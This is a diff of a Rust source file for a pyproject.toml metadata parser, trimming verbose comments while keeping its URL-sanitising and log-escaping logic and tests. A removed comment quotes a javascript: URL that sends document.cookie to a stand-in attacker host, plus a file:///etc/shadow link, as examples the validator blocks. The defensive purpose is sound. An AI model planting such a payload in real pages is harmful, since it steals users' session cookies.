@@ -1,17 +1,6 @@
 //! Python stack `project_identity` + `project_units` providers.
-//!
-//! Parses `pyproject.toml` (PEP 621) for name, version, description, license,
-//! authors, Python requirement, homepage, and repository. Detects uv by the
-//! presence of `uv.lock` or `[tool.uv]` and surfaces it in the stack detail.
-//! Workspace members come from `[tool.uv.workspace].members`.
-//!
-//! Parse and read errors fall back to defaults; non-NotFound read errors and
-//! parse errors are reported via `tracing` (`debug!` / `warn!`) so a malformed
-//! manifest does not silently look like a missing one.
 
-// `unwrap_used` only: the test modules `.unwrap()` tempdir / serde results
-// throughout, and a `Result`-returning test would bury the assertion. Nothing
-// wider is allowed — `docs/clippy.md` requires the narrowest scope that works.
+// `unwrap_used` only: tests unwrap tempdir / serde results throughout.
 #![cfg_attr(test, allow(clippy::unwrap_used))]
 
 mod units;
@@ -19,9 +8,6 @@ mod units;
 use std::path::Path;
 
 use ops_about::identity::{ParsedManifest, provide_identity_from_manifest};
-// The trim, control-character and URL-scheme policies are shared with the
-// Node provider through `ops_about::text_util`, so both stacks are pinned to
-// one definition of each rather than to copies that can drift.
 use ops_about::text_util::{contains_control_chars, has_allowed_url_scheme, trim_nonempty};
 use ops_core::project_identity::{AboutFieldDef, base_about_fields, insert_homepage_field};
 use ops_extension::{Context, DataProvider, DataProviderError, ExtensionType};
@@ -32,8 +18,7 @@ const DESCRIPTION: &str = "Python project identity";
 const SHORTNAME: &str = "about-python";
 const DATA_PROVIDER_NAME: &str = "project_identity";
 
-/// Python about extension: registers the `project_identity` and
-/// `project_units` providers over `pyproject.toml`.
+/// Python about extension over `pyproject.toml`.
 #[non_exhaustive]
 pub struct AboutPythonExtension;
 
@@ -68,9 +53,6 @@ impl DataProvider for PythonIdentityProvider {
     }
 
     fn provide(&self, ctx: &mut Context) -> Result<serde_json::Value, DataProviderError> {
-        // The parse-once / build-identity scaffold lives in `ops_about`;
-        // this provider only projects pyproject.toml onto a
-        // [`ParsedManifest`].
         provide_identity_from_manifest(ctx.working_directory(), |root| {
             let Pyproject {
                 name,
@@ -84,19 +66,12 @@ impl DataProvider for PythonIdentityProvider {
                 has_tool_uv,
             } = parse_pyproject(root).unwrap_or_default();
 
-            // `symlink_metadata`, as in the Node provider's lockfile probe,
-            // so a hostile `uv.lock` symlink is not followed to an arbitrary
-            // target during workspace probing.
+            // `symlink_metadata` so a hostile `uv.lock` symlink is not followed.
             let uses_uv = std::fs::symlink_metadata(root.join("uv.lock")).is_ok() || has_tool_uv;
             let stack_detail = build_stack_detail(requires_python.as_deref(), uses_uv);
 
-            // The packages row carries the same count the units provider
-            // lists — one per resolved `[tool.uv.workspace]` member — read
-            // through the shared manifest cache, so the card and the
-            // workspace table cannot drift. A single-package project (no
-            // workspace table, or member globs matching nothing) keeps
-            // `None`: a label with no value renders a blank row, and "1"
-            // would say nothing.
+            // Same resolved member set as the units provider, so card and table cannot drift;
+            // a single-package project keeps `None` ("1" would say nothing).
             let workspace_members = units::read_workspace_members(root);
             let module_count = (!workspace_members.is_empty()).then_some(workspace_members.len());
 
@@ -117,8 +92,6 @@ impl DataProvider for PythonIdentityProvider {
     }
 }
 
-/// Compose the `stack_detail` string from optional `requires-python` value
-/// and a boolean indicating whether uv is in use.
 fn build_stack_detail(requires_python: Option<&str>, uses_uv: bool) -> Option<String> {
     match (requires_python, uses_uv) {
         (Some(v), true) => Some(format!("Python {v} · uv")),
@@ -127,8 +100,6 @@ fn build_stack_detail(requires_python: Option<&str>, uses_uv: bool) -> Option<St
         (None, false) => None,
     }
 }
-
-// --- pyproject.toml parsing (PEP 621) ---
 
 #[derive(Debug, Default)]
 struct Pyproject {
@@ -143,26 +114,15 @@ struct Pyproject {
     has_tool_uv: bool,
 }
 
-/// `[project]` is held as an untyped `toml::Table` and each key is projected
-/// onto its own shape by [`project_field`], rather than deserialised into one
-/// all-or-nothing struct.
-///
-/// `Option<T>` on a struct field models *absence*, never a *type mismatch*, so
-/// a single struct would abort the whole deserialisation on one bad key. A
-/// manifest carrying `authors = ["Alice <a@x.com>"]` — the Poetry
-/// `[tool.poetry]` spelling that authors migrating to PEP 621 routinely carry
-/// over — is well-formed TOML and mostly valid PEP 621, and must not collapse
-/// the identity to the directory-name fallback while `name` and `version` sit
-/// well-formed in the same table.
+/// `[project]` is projected key by key via [`project_field`] so one mistyped key
+/// (e.g. Poetry-style `authors`) cannot collapse the whole identity.
 #[derive(Debug, Deserialize)]
 struct RawPyproject {
     project: Option<toml::Table>,
     tool: Option<RawTool>,
 }
 
-/// Deserialise one `[project]` key, degrading that key alone on a type
-/// mismatch: a failure warns with the offending field path and yields `None`,
-/// so every other key still populates the identity.
+/// Deserialise one `[project]` key; a type mismatch warns and degrades that key alone.
 fn project_field<T>(project: &toml::Table, key: &str, manifest_path: &Path) -> Option<T>
 where
     T: for<'de> Deserialize<'de>,
@@ -171,8 +131,7 @@ where
     match T::deserialize(value.clone()) {
         Ok(parsed) => Some(parsed),
         Err(e) => {
-            // Debug-format the path so embedded newlines / ANSI in an
-            // attacker-controlled checkout path cannot forge log records.
+            // Debug-format: the checkout path may carry newlines / ANSI that forge log records.
             tracing::warn!(
                 path = ?manifest_path.display(),
                 field = %format!("project.{key}"),
@@ -198,13 +157,7 @@ struct RawAuthor {
     email: Option<String>,
 }
 
-/// One entry of `[project].authors`.
-///
-/// PEP 621 specifies the `{ name, email }` table form, but the bare-string
-/// form (`authors = ["Alice <a@x.com>"]`) is what Poetry
-/// uses and is common in the wild. Accepting both — and tolerating anything
-/// else as a skipped entry rather than a hard deserialisation failure — keeps
-/// one odd author from discarding the rest of `[project]`.
+/// One `[project].authors` entry: PEP 621 table, Poetry bare string, or skipped junk.
 #[derive(Debug, Deserialize)]
 #[serde(untagged)]
 enum RawAuthorEntry {
@@ -213,12 +166,7 @@ enum RawAuthorEntry {
     Unsupported(toml::Value),
 }
 
-/// One entry of `[project.urls]`.
-///
-/// PEP 621 specifies string values, but nothing stops tooling drift or hand edits from emitting a nested table
-/// (`Funding = { url = "..." }`) or another non-string shape. Degrading
-/// per-entry — mirroring `RawAuthorEntry` — keeps one odd value from failing
-/// the whole map and discarding both `homepage` and `repository`.
+/// One `[project.urls]` value; non-strings degrade per entry instead of failing the map.
 #[derive(Debug, Deserialize)]
 #[serde(untagged)]
 enum RawUrlEntry {
@@ -228,28 +176,17 @@ enum RawUrlEntry {
 
 #[derive(Debug, Deserialize)]
 struct RawTool {
-    // Only the presence of `[tool.uv]` matters, so `serde::de::IgnoredAny`
-    // skips the entire subtree — often dev-dependencies, sources and indexes
-    // — instead of materialising a `toml::Value` that is thrown away.
+    // `IgnoredAny`: only presence matters, so the subtree is skipped, not materialised.
     uv: Option<serde::de::IgnoredAny>,
 }
 
-/// Read and project the root `pyproject.toml` onto [`Pyproject`], or `None`
-/// when it is absent or unparseable.
 fn parse_pyproject(project_root: &Path) -> Option<Pyproject> {
-    // `pyproject.toml` is read at most once per project root for the lifetime
-    // of the process; the units provider deserialises its own shape from the
-    // same cached text. Projecting straight from that text with
-    // `toml::from_str` keeps each provider call from materialising a fresh
-    // 2-10 KB `toml::Value` tree.
+    // Read once per root via the shared cache; the units provider parses the same text.
     let text = ops_about::manifest_cache::for_filename("pyproject.toml").read(project_root)?;
     let raw: RawPyproject = match toml::from_str(&text) {
         Ok(r) => r,
         Err(e) => {
-            // The manifest path is included so a multi-root `ops about` run
-            // can attribute the failure, and Debug-formatted so embedded
-            // newlines / ANSI in an attacker-controlled checkout path cannot
-            // forge log lines.
+            // Path included for multi-root attribution; Debug-formatted against log forging.
             tracing::warn!(
                 path = ?project_root.join("pyproject.toml").display(),
                 error = %e,
@@ -271,11 +208,6 @@ fn parse_pyproject(project_root: &Path) -> Option<Pyproject> {
     Some(out)
 }
 
-/// Project the `[project]` table onto `out`, one key at a time.
-///
-/// Each key degrades independently through [`project_field`]: a type
-/// mismatch on one key warns and yields `None` for that field alone, so the
-/// remaining keys still populate the identity.
 fn apply_project_table(project: &toml::Table, manifest_path: &Path, out: &mut Pyproject) {
     out.name = trim_nonempty(project_field::<String>(project, "name", manifest_path));
     out.version = trim_nonempty(project_field::<String>(project, "version", manifest_path));
@@ -300,29 +232,19 @@ fn apply_project_table(project: &toml::Table, manifest_path: &Path, out: &mut Py
     }
 }
 
-/// PEP 621 license can be a string, `{ text = "..." }`, or `{ file = "LICENSE" }`.
-/// The file form is a *path* to a file, not an SPDX identifier, so passing it
-/// through as the license name is misleading. When only `file` is set, surface
-/// it explicitly as `License file: <name>` so the About card communicates that
-/// an SPDX identifier was not declared but a license file is present. License
-/// text is trimmed and dropped when empty, so a whitespace-only field does not
-/// render as a blank bullet.
+/// PEP 621 license: string, `{ text }` or `{ file }`. A file is a path, not SPDX,
+/// so it surfaces as `License file: <name>`; blank text is dropped.
 fn normalize_license(license: LicenseField) -> Option<String> {
     match license {
         LicenseField::Text(s) => trim_nonempty(Some(s)),
-        // The arms are tried in *value* order, not field order: matching on
-        // `text: Some(_)` first would let a whitespace-only `text` claim the
-        // match and return `None`, making the `file` arm unreachable for
-        // `{ text = "  ", file = "LICENSE" }` — a shape any generator that
-        // emits every PEP 621 key produces.
+        // Tried in value order: a whitespace-only `text` must not shadow the `file` arm
+        // for `{ text = "  ", file = "LICENSE" }`.
         LicenseField::Table { text, file } => trim_nonempty(text)
             .or_else(|| trim_nonempty(file).map(|f| format!("License file: {f}"))),
     }
 }
 
-/// Render `[project].authors` entries as display lines. Each component is
-/// trimmed and dropped when empty, so a whitespace-only field does not render
-/// as a blank bullet — matching `package.json`'s `format_person`.
+/// Blank author components are dropped rather than rendered as empty bullets.
 fn format_authors(authors: Vec<RawAuthorEntry>, manifest_path: &Path) -> Vec<String> {
     authors
         .into_iter()
@@ -333,18 +255,11 @@ fn format_authors(authors: Vec<RawAuthorEntry>, manifest_path: &Path) -> Vec<Str
                 match (name, email) {
                     (Some(n), Some(e)) => Some(format!("{n} <{e}>")),
                     (Some(n), None) => Some(n),
-                    // The email-only case renders as `<email>`, matching
-                    // `extensions-node/about::format_person`: both providers
-                    // feed the same About card schema, and a bare email next
-                    // to "Name <email>" entries reads inconsistently in a
-                    // multi-author list.
+                    // `<email>` matches the Node provider's `format_person` on the shared About card.
                     (None, Some(e)) => Some(format!("<{e}>")),
                     (None, None) => None,
                 }
             }
-            // The Poetry-style bare string is already in the rendered
-            // `Name <email>` shape, so it passes through after the same
-            // trim-and-drop.
             RawAuthorEntry::Name(s) => trim_nonempty(Some(s)),
             RawAuthorEntry::Unsupported(value) => {
                 tracing::warn!(
@@ -360,10 +275,7 @@ fn format_authors(authors: Vec<RawAuthorEntry>, manifest_path: &Path) -> Vec<Str
         .collect()
 }
 
-/// Degrade the `[project.urls]` table per-entry. A non-string value (e.g. the nested `Funding = { url = ... }` shape PEP 621
-/// tooling drift produces) warns with the offending key and is skipped, so
-/// the string-valued siblings still populate the About card — the same
-/// per-entry recovery `RawAuthorEntry::Unsupported` gives `authors`.
+/// Skip (with a warn) non-string `[project.urls]` values so string siblings survive.
 fn filter_url_entries(
     entries: std::collections::BTreeMap<String, RawUrlEntry>,
     manifest_path: &Path,
@@ -375,10 +287,7 @@ fn filter_url_entries(
                 out.insert(key, url);
             }
             RawUrlEntry::Unsupported(value) => {
-                // The key derives from verbatim `pyproject.toml` text, so it
-                // is Debug-formatted — the same policy as the
-                // `normalize_urls` collision warn — to keep embedded newlines
-                // / ANSI from forging log records.
+                // Key is verbatim manifest text: Debug-format against log forging.
                 tracing::warn!(
                     path = ?manifest_path.display(),
                     field = "project.urls",
@@ -396,16 +305,8 @@ fn filter_url_entries(
 fn extract_urls(
     urls: &std::collections::BTreeMap<String, String>,
 ) -> (Option<String>, Option<String>) {
-    // Each URL key is normalised exactly once per About call, and both
-    // `pick_url` calls below read the result.
     let normalized = normalize_urls(urls);
-    // PEP 621 distinguishes `Homepage` from `Documentation` as separate,
-    // semantically distinct labels. Folding
-    // `documentation` into the homepage slot misrepresents a docs-only
-    // pyproject as having its docs URL as the homepage, and silently
-    // discards Documentation when both are present. Drop it from the
-    // homepage candidate list so its absence falls through to None. If the
-    // About card grows a Documentation field, surface it as its own bullet.
+    // `Documentation` is a distinct PEP 621 label, deliberately not a homepage fallback.
     let homepage = pick_url(&normalized, &["homepage", "home", "home-page"]);
     let repository = pick_url(
         &normalized,
@@ -414,21 +315,8 @@ fn extract_urls(
     (homepage, repository)
 }
 
-/// Index `[project.urls]` by normalised key for case- and spelling-tolerant
-/// lookup.
-///
-/// PEP 621 places no constraints on key casing or spelling (`Homepage`,
-/// `homepage`, `Home Page`, `home-page` are all common), so each key goes
-/// through `normalize_url_key`: trimmed, lowercased, and `-` treated as a
-/// space. Lookups through `pick_url` therefore need only one candidate per
-/// kebab/space variant.
-///
-/// When two source keys normalise to the same key (`"Homepage"` and
-/// `"home page"`), the first-seen entry wins and a `tracing::warn!` names
-/// both raw keys and both URLs.
-///
-/// Returns a map from normalised key to the first-seen `(raw_key, url)`
-/// pair.
+/// Index `[project.urls]` by normalised key (trimmed, lowercased, `-` as space).
+/// On collision the first-seen entry wins and a warn names both raw keys and URLs.
 fn normalize_urls(
     urls: &std::collections::BTreeMap<String, String>,
 ) -> std::collections::HashMap<String, (&String, &String)> {
@@ -437,14 +325,8 @@ fn normalize_urls(
     for (k, v) in urls {
         let norm = normalize_url_key(k);
         if let Some((first_key, first_url)) = out.get(&norm) {
-            // Every field here derives from verbatim `pyproject.toml` text
-            // — an untrusted key or URL carrying a newline or an SGR sequence
-            // could otherwise forge a log record. Debug-format them all so
-            // they arrive quoted and escaped.
-            // `normalized_key` is no exception: `normalize_url_key` only
-            // trims the *ends*, lowercases, and maps `-` to a space, so an
-            // interior newline or ESC survives normalisation untouched and
-            // Display-formatting it would reopen the same hole.
+            // All fields are untrusted manifest text, so Debug-format them. `normalized_key` too:
+            // normalisation only trims the ends, so an interior newline or ESC survives.
             tracing::warn!(
                 normalized_key = ?norm,
                 first_key = ?first_key,
@@ -469,21 +351,9 @@ fn pick_url(
         let target_norm = normalize_url_key(target);
         normalized.get(&target_norm).map(|(_, v)| (*v).clone())
     });
-    // The shared trim-and-drop helper keeps a whitespace-only URL rendering
-    // as "no homepage" rather than an empty About bullet.
-    //
-    // Beyond that, `pyproject.toml` is untrusted input and the value ends up
-    // as a clickable link in the About card, `ops about --json`, and every
-    // markdown / HTML surface downstream. Any control byte (C0 / DEL /
-    // Unicode `is_control`) drops the field, because stripping would silently
-    // concatenate the attacker-controlled tail
-    // (`https://demo.dev\nINJECT` → `https://demo.devINJECT`) into a working
-    // URL. The scheme must then be in the `http(s)` allowlist, so a
-    // `Homepage = "javascript:fetch('https://evil.tld/?c='+document.cookie)"`
-    // or `Repository = "file:///etc/shadow"` never reaches those surfaces;
-    // scheme-less values are rejected rather than guessed at. Both rejections
-    // drop the field rather than emit a partial URL — the same policy
-    // `extensions-node/about::repo_url::normalize_repo_url` applies.
+    // Untrusted input that becomes a clickable link: blank values, control bytes (stripping
+    // would splice the tail into a working URL) and non-`http(s)` schemes are dropped,
+    // never repaired.
     trim_nonempty(raw).filter(|s| !contains_control_chars(s)).filter(|s| has_allowed_url_scheme(s))
 }
 
@@ -497,18 +367,10 @@ mod tests {
     use ops_core::project_identity::ProjectIdentity;
     use ops_core::test_utils::capture_tracing;
 
-    /// Write a `pyproject.toml` into a fresh tempdir and run the identity
-    /// provider over it. The tempdir / write / `test_context` / deserialise
-    /// preamble lives here once, so each test below is the one line that
-    /// states its contract and a `provide` signature change is a single
-    /// edit.
     fn identity_from(pyproject: &str) -> ProjectIdentity {
         identity_from_with_files(pyproject, &[])
     }
 
-    /// [`identity_from`] plus extra fixture files written relative to the
-    /// project root — `uv.lock` and `.git/config` are the two cases that need
-    /// them.
     fn identity_from_with_files(pyproject: &str, extra: &[(&str, &str)]) -> ProjectIdentity {
         let dir = tempfile::tempdir().unwrap();
         ops_about::test_support::write_file(&dir.path().join("pyproject.toml"), pyproject);
@@ -518,17 +380,12 @@ mod tests {
         identity_at(dir.path())
     }
 
-    /// Run the provider against an existing project root. Split out so the
-    /// no-manifest case can share the deserialise step without writing one.
     fn identity_at(root: &Path) -> ProjectIdentity {
         let provider = PythonIdentityProvider;
         let mut ctx = ops_extension::Context::test_context(root.to_path_buf());
         serde_json::from_value(provider.provide(&mut ctx).unwrap()).unwrap()
     }
 
-    /// Manifest paths reach `tracing::warn!` through the `?` formatter, so
-    /// embedded newlines or ANSI escapes cannot forge multi-line log
-    /// records.
     #[test]
     fn pyproject_path_debug_escapes_control_characters() {
         let p = Path::new("a\nb\u{1b}[31mc/pyproject.toml");
@@ -638,17 +495,9 @@ authors = [{ name = "rsvaleri" }]
         assert_eq!(id.license.as_deref(), Some("MIT"));
         assert_eq!(id.authors, vec!["rsvaleri"]);
         assert_eq!(id.module_label, "packages");
-        // A single-package (non-workspace) pyproject keeps
-        // `module_count = None` — the packages row carries no value.
         assert_eq!(id.module_count, None);
     }
 
-    /// On one uv-workspace fixture, the identity
-    /// card's `module_count` and the units provider's list must come from the
-    /// same resolved member set, so the packages row and the workspace table
-    /// cannot drift. Asserted together on the same fixture, with a member
-    /// directory that resolves and one that does not (no pyproject.toml), so
-    /// the count follows the *resolved* set rather than the raw glob text.
     #[test]
     fn uv_workspace_module_count_equals_the_units_provider_length() {
         let dir = tempfile::tempdir().unwrap();
@@ -671,8 +520,6 @@ members = ["packages/*"]
             &dir.path().join("packages/beta/pyproject.toml"),
             "[project]\nname = \"beta\"\nversion = \"2.0.0\"\n",
         );
-        // A directory under the glob with no pyproject.toml resolves to no
-        // unit — and must not be counted.
         std::fs::create_dir_all(dir.path().join("packages/not-a-pkg")).unwrap();
 
         let mut ctx = ops_extension::Context::test_context(dir.path().to_path_buf());
@@ -734,10 +581,6 @@ license = { file = "LICENSE" }
         assert_eq!(id.license.as_deref(), Some("License file: LICENSE"));
     }
 
-    /// A whitespace-only `text` must not claim the match and drop the
-    /// license: the `file` arm has to stay reachable for
-    /// `{ text = "  ", file = "LICENSE" }`, a shape any generator that emits
-    /// every PEP 621 key produces.
     #[test]
     fn blank_license_text_falls_through_to_the_file_form() {
         let id = identity_from(
@@ -752,8 +595,6 @@ license = { text = "  ", file = "LICENSE" }
         assert_eq!(id.license.as_deref(), Some("License file: LICENSE"));
     }
 
-    /// The fall-through must not resurrect a blank `file` either — both
-    /// whitespace-only still drops the field.
     #[test]
     fn blank_license_text_and_file_still_drops() {
         let id = identity_from(
@@ -768,7 +609,6 @@ license = { text = "  ", file = "  " }
         assert!(id.license.is_none(), "got: {:?}", id.license);
     }
 
-    /// A `text`-only table and an empty table keep their existing behaviour.
     #[test]
     fn license_table_text_only_and_empty_table_are_unchanged() {
         let id = identity_from(
@@ -828,11 +668,6 @@ Repository = "https://github.com/x/demo"
         assert_eq!(id.repository.as_deref(), Some("https://github.com/x/demo"));
     }
 
-    /// A `[project.urls]` table with one non-string value is well-formed
-    /// TOML and must not fail the whole map, taking both homepage and
-    /// repository with it. The string-valued siblings survive and the skipped
-    /// entry warns once, naming its key with a recovery field — the same
-    /// per-entry degradation `RawAuthorEntry::Unsupported` gives `authors`.
     #[test]
     fn mixed_value_urls_table_keeps_string_siblings_and_warns_per_entry() {
         let (id, warn_count) = ops_core::test_utils::count_warnings(|| {
@@ -855,9 +690,6 @@ Funding = { url = "https://sponsor.dev" }
         assert_eq!(warn_count, 1);
     }
 
-    /// A whitespace-only URL drops to `None` instead of rendering as an
-    /// empty About bullet, matching the trim-and-drop policy applied to
-    /// name / license / requires-python / authors.
     #[test]
     fn whitespace_only_url_resolves_to_none() {
         let id = identity_from(
@@ -878,11 +710,6 @@ Homepage = "   "
         );
     }
 
-    /// A `[project.urls]` value containing an embedded newline must not
-    /// survive into `ProjectIdentity.homepage` — the same drop-not-strip
-    /// policy the Node provider applies to `repository`. Stripping would
-    /// silently concatenate `https://demo.dev\nINJECTED` into a clickable
-    /// attacker-named URL; dropping surfaces the field as missing.
     #[test]
     fn homepage_with_embedded_newline_drops_field() {
         let id = identity_from(
@@ -903,9 +730,6 @@ Homepage = "https://demo.dev\nINJECTED"
         );
     }
 
-    /// A `[project.urls]` Repository value containing an
-    /// embedded ANSI escape (U+001B) must not survive — would otherwise
-    /// repaint the operator terminal when the About card is rendered.
     #[test]
     fn repository_with_embedded_ansi_drops_field() {
         let id = identity_from(
@@ -926,11 +750,6 @@ Repository = "https://demo.dev\u001b[31mfake"
         );
     }
 
-    /// `pyproject.toml` is untrusted input, so a
-    /// `[project.urls]` value whose scheme is not on the `http(s)` allowlist
-    /// must drop the field to `None` rather than reach the About card, the
-    /// markdown / HTML surfaces, or `ops about --json` as a clickable
-    /// `javascript:` / `data:` payload or a `file:` exfiltration link.
     #[test]
     fn non_allowlisted_url_schemes_drop_the_homepage_and_repository() {
         for hostile in [
@@ -964,10 +783,6 @@ Repository = "{hostile}"
         }
     }
 
-    /// A scheme-less value is rejected rather than
-    /// guessed at — inventing `https://` would fabricate a link the manifest
-    /// never declared. The repository slot has a git-remote fallback, so this
-    /// pins the homepage slot where a rejection is directly observable.
     #[test]
     fn scheme_less_homepage_is_rejected() {
         let id = identity_from(
@@ -984,10 +799,6 @@ Homepage = "example.com/x"
         assert!(id.homepage.is_none(), "got: {:?}", id.homepage);
     }
 
-    /// PEP 621 distinguishes `Homepage` from
-    /// `Documentation`. A pyproject with only a `Documentation` URL must NOT
-    /// have its docs URL surfaced as the project homepage — the homepage
-    /// field should fall through to None.
     #[test]
     fn documentation_only_url_does_not_become_homepage() {
         let id = identity_from(
@@ -1008,18 +819,10 @@ Documentation = "https://docs.x"
         );
     }
 
-    /// Two raw keys that collapse under `normalize_url_key` keep the
-    /// **first-seen** (`BTreeMap`-order) entry and warn, rather than letting
-    /// a plain `.collect()` pick an arbitrary last-write-wins winner —
-    /// rewriting `normalize_urls` as `urls.iter().map(...).collect()` fails
-    /// here.
     #[test]
     fn colliding_url_keys_keep_the_first_seen_entry_and_warn() {
         let mut urls = std::collections::BTreeMap::new();
-        // `normalize_url_key` lowercases and maps `-` to a space, so
-        // "Home-Page" and "home page" both collapse to "home page".
-        // BTreeMap order: "Home-Page" (uppercase H, 0x48) sorts before
-        // "home page" (lowercase h, 0x68), so "Home-Page" is first-seen.
+        // Both collapse to "home page"; "Home-Page" sorts first in BTreeMap order.
         urls.insert("Home-Page".to_string(), "https://first.dev".to_string());
         urls.insert("home page".to_string(), "https://second.dev".to_string());
 
@@ -1047,10 +850,6 @@ Documentation = "https://docs.x"
         assert!(logs.contains("recovery=\"keep-first\""), "warn must state the recovery: {logs}");
     }
 
-    /// `normalize_url_key` only trims the *ends* of the key, so an
-    /// interior newline or ESC survives into `norm`. The collision warn must
-    /// therefore Debug-format `normalized_key` too — Display-formatting it
-    /// would let a hostile `[project.urls]` key forge a log record.
     #[test]
     fn colliding_url_keys_escape_control_chars_in_the_normalized_key() {
         let mut urls = std::collections::BTreeMap::new();
@@ -1067,8 +866,6 @@ Documentation = "https://docs.x"
         );
     }
 
-    /// The same contract end to end, through a real manifest rather than a
-    /// hand-built map.
     #[test]
     fn colliding_url_keys_in_a_manifest_keep_the_first_seen_homepage() {
         let id = identity_from(
@@ -1096,10 +893,6 @@ Home-Page = "https://first.dev"
         assert!(id.stack_detail.is_none());
     }
 
-    /// The crate doc promises that a *malformed* manifest falls back to
-    /// defaults *and* says so via `tracing::warn!`, so a broken manifest does
-    /// not silently look like a missing one. Both halves are asserted here,
-    /// so deleting the warn fails the suite.
     #[test]
     fn invalid_pyproject_falls_back_to_directory_name_and_warns() {
         let dir = tempfile::tempdir().unwrap();
@@ -1119,10 +912,6 @@ Home-Page = "https://first.dev"
         assert!(logs.contains("pyproject.toml"), "warn must name the manifest path: {logs}");
     }
 
-    /// `authors` written as a list of bare strings is
-    /// the Poetry spelling and is common in the wild. It must not discard the
-    /// rest of `[project]`, and the entries themselves are already in the
-    /// rendered `Name <email>` shape.
     #[test]
     fn bare_string_authors_parse_and_keep_the_rest_of_the_project_table() {
         let id = identity_from(
@@ -1141,9 +930,6 @@ authors = ["Alice <a@x.com>", "Bob"]
         assert_eq!(id.authors, vec!["Alice <a@x.com>", "Bob"]);
     }
 
-    /// A type mismatch on one `[project]` key must
-    /// degrade that key alone — every other field still populates — and the
-    /// failure must be visible in a warn naming the offending field path.
     #[test]
     fn one_malformed_project_field_degrades_only_that_field() {
         let dir = tempfile::tempdir().unwrap();
@@ -1171,8 +957,6 @@ requires-python = ">=3.11"
         assert!(logs.contains("recovery=\"skip-field\""), "warn must state the recovery: {logs}");
     }
 
-    /// An author entry that is neither the PEP 621
-    /// table nor a bare string is skipped, not fatal to the whole list.
     #[test]
     fn unsupported_author_entry_is_skipped_not_fatal() {
         let id = identity_from(
@@ -1188,10 +972,6 @@ authors = [{ name = "Alice" }, 42]
         assert_eq!(id.authors, vec!["Alice"]);
     }
 
-    /// An email-only author renders as `<email>`, so the Python provider
-    /// matches `extensions-node`'s `format_person`.
-    /// Without the brackets, a bare email next to "Name <email>" entries
-    /// renders ambiguously in a multi-author card.
     #[test]
     fn email_only_author_renders_with_angle_brackets() {
         let id = identity_from(
@@ -1239,11 +1019,6 @@ version = "0.1.0"
         assert_eq!(id.repository.as_deref(), Some("https://github.com/o/r"));
     }
 
-    /// The `register_data_providers` closure in `impl_extension!` discards
-    /// each `registry.register` result with `let _ =`, so a dropped line
-    /// would silently unregister the packages card. Runs the real closure and
-    /// asserts both providers land under distinct keys and each answers with
-    /// its own payload shape.
     #[test]
     fn extension_registers_identity_and_units_providers() {
         use ops_extension::{DataRegistry, Extension};
@@ -1256,8 +1031,7 @@ version = "0.1.0"
             "both providers must land under distinct keys"
         );
 
-        // Distinct payloads prove distinct providers, not one key answering
-        // twice: identity is a ProjectIdentity object, units an array.
+        // Distinct payloads prove distinct providers: identity is an object, units an array.
         let dir = tempfile::tempdir().unwrap();
         ops_about::test_support::write_file(
             &dir.path().join("pyproject.toml"),
